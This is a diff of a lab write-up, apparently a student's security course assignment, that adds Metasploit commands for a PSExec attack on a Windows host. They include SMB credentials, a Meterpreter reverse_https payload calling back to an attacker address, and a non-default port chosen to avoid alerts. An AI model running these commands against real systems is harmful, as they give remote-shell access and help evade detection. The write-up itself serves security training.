@@ -518,11 +518,40 @@ netsh advfirewall set allprofiles state on
 
 **Steps:**
 
-4. Search for and configure the PSExec module in Metasploit  
-5. Set all required options (RHOST, SMBUSER, SMBPASS) and verify with show options  
-6. Use a Meterpreter payload: windows/x64/meterpreter/reverse\_https  
-7. Use a non-default port (not 4444\) to avoid triggering common alerts  
-8. Execute the module and verify the Meterpreter session is established  
+4. Search for and configure the PSExec module in Metasploit
+* On my Kali attack VM, launch `msfconsole`:
+```
+msfconsole -q
+search psexec
+```
+* Output Screenshot:
+<img width="816" height="894" alt="image" src="https://github.com/user-attachments/assets/45d1fbb6-8213-4ec6-9ab6-2df36bc2689b" />
+
+
+5. Set all required options (RHOST, SMBUSER, SMBPASS) and verify with show options
+```
+use exploit/windows/smb/psexec
+set RHOSTS 10.0.17.50
+set SMBUSER champuser
+set SMBPASS <password>
+```
+6. Use a Meterpreter payload: `windows/x64/meterpreter/reverse\_https`:
+```
+set PAYLOAD windows/x64/meterpreter/reverse_https
+```
+
+7. Use a non-default port (not 4444) to avoid triggering common alerts 
+```
+set LHOST 10.0.17.25
+set LPORT 3333
+``` 
+8. Execute the module and verify the Meterpreter session is established
+```
+show options
+exploit
+```
+
+* Output Screenshot All put together:  
 9. Run getuid to confirm your user security context  
 10. Execute the following enumeration commands in Meterpreter and document each:  
     - ipconfig  
